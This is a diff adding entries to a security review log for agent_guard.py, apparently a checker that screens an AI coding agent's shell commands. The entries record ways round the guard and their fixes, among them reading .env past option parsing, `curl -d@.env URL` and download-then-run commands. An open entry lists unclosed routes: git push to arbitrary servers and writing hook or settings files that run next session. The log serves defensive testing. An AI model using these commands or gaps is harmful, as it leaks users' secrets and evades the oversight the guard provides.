@@ -1793,6 +1793,42 @@
       "check": "pytest tests/test_handover_pack.py -k \"line_endings or through_a_link\" tests/test_guard_review72.py -k parallel_events",
       "status": "fixed",
       "fix": "the limit no longer depends on line endings; the linked-file test expects the pack to stop and name the file; _state_add retries the folder creation and takes the next free nanosecond when a name is taken. The Windows cause is an inference: the CI run on the fixed commit is the check."
+    },
+    {
+      "id": "V73-01",
+      "severity": "high",
+      "where": "agent_guard.py READER scan table",
+      "what": "Round 8: every reader (cat, od, paste, column, fold, fmt, pr, strings, expand, iconv, less, more, hexdump, head, cut, nl, xxd) shared one case-insensitive value-option table, so `cat -n .env` or `od -c .env` read -n or -c as an option that takes a value and the secret file name after it was never judged. Fixed: a word taken as an option value is still judged when it names a secret file (scan vsec).",
+      "check": "tests/test_guard_review73.py::test_a_flag_does_not_hide_a_secret_file_name",
+      "status": "fixed",
+      "fix": ""
+    },
+    {
+      "id": "V73-02",
+      "severity": "high",
+      "where": "agent_guard.py downloader",
+      "what": "Round 8: joined short options skipped the upload and write checks: `curl -d@.env URL`, `-Ffile=@.env`, `-sSLo x.sh URL && sh x.sh`, `-sO`, `-sSLO`, `--remote-name`, `wget -qO`. Fixed: short clusters are read left to right like getopt, joined output values are judged as writes, and a download that keeps the remote name followed by running a file asks.",
+      "check": "tests/test_guard_review73.py::test_joined_curl_and_wget_options_are_read",
+      "status": "fixed",
+      "fix": ""
+    },
+    {
+      "id": "V73-03",
+      "severity": "high",
+      "where": "agent_guard.py tool_option_risk, git, zip, env",
+      "what": "Round 8: git apply or am --directory and --unsafe-paths, git init --separate-git-dir (write outside the project); zip -TT and --unzip-command, cargo --config, gcc -wrapper, rake -e, rails runner, yarn node and yarn config --no-redacted, pnpm recursive exec, yarn workspaces foreach exec, bun pm trust, mvn help goals, gradle -I, dotnet fsi (run a program or print a credential); env, printenv, set and export -p (dump the environment). Fixed one by one; `env | grep NODE` stays quiet.",
+      "check": "tests/test_guard_review73.py::test_tool_options_that_run_or_write_or_dump_are_not_quiet",
+      "status": "fixed",
+      "fix": ""
+    },
+    {
+      "id": "V73-O1",
+      "severity": "high",
+      "where": "agent_guard.py (design)",
+      "what": "Round 8 found three more holes of the same kind as V72-O8 (an option or sub command the guard has not heard of). They are closed one by one; the class is not. Open: git push, pull, fetch and remote add to any URL send history to a server of the caller's choice; project files that run next session (.claude/settings.json, hooks, .mcp.json, .vscode/tasks.json, CLAUDE.md) can be written without a question; git config can print tokens held in remote URLs. Round 9 was not run.",
+      "check": "",
+      "status": "open",
+      "fix": ""
     }
   ]
 }
